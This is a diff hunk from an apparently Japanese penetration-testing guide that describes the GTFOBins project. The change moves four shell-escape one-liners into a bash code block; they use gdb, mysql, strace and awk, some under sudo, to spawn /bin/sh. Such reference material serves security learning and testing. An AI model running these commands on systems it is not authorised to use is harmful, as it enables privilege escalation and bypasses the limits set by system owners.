@@ -1664,10 +1664,12 @@ void hijack() {
 
 このプロジェクトでは、制限付きシェルからの脱出、権限昇格や昇格した権限の維持、ファイル転送、バインドシェルやリバースシェルの起動など、その他の侵入後の作業に悪用できるUnixバイナリの正規の機能を収集しています。
 
-> gdb -nx -ex '!sh' -ex quit\
-> sudo mysql -e '! /bin/sh'\
-> strace -o /dev/null /bin/sh\
-> sudo awk 'BEGIN {system("/bin/sh")}
+```bash
+gdb -nx -ex '!sh' -ex quit
+sudo mysql -e '! /bin/sh'
+strace -o /dev/null /bin/sh
+sudo awk 'BEGIN {system("/bin/sh")}'
+```
 
 
 {{#ref}}
